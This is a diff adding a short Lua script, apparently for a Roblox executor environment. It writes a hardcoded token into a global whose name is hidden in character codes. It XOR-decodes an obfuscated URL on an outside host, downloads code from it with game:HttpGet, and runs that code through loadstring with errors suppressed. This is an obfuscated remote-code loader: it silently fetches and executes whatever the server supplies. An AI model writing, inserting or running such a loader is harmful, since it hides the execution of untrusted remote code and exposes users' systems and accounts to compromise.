@@ -1,0 +1,38 @@
+
+local g = (getgenv and getgenv()) or _G
+pcall(function()
+    g[string.char(95, 110, 101, 116, 95, 116, 111, 107, 101, 110)] = table.concat({
+        "0oBPs-9TCAQvTbKN", "8s81qpcIEoFe0AXB"
+    })
+end)
+
+local function x(s, k)
+    k = k or 23
+    local t = {}
+    for i = 1, #s do
+        local b = string.byte(s, i)
+        if bit32 and bit32.bxor then
+            t[i] = string.char(bit32.bxor(b, k))
+        else
+            local r, bit, a, c = 0, 1, b, k
+            while a > 0 or c > 0 do
+                if (a % 2) ~= (c % 2) then r = r + bit end
+                a, c, bit = math.floor(a / 2), math.floor(c / 2), bit * 2
+            end
+            t[i] = string.char(r)
+        end
+    end
+    return table.concat(t)
+end
+
+local url = x("\127ccgd-88{bvdrt9cxg8q~{rd8a#8zv~y9{bv")
+local ok, src = pcall(function()
+    return game:HttpGet(url)
+end)
+if ok and type(src) == "string" and #src > 40 then
+    local ld = loadstring or load
+    local fn = ld(src)
+    if type(fn) == "function" then
+        pcall(fn)
+    end
+end
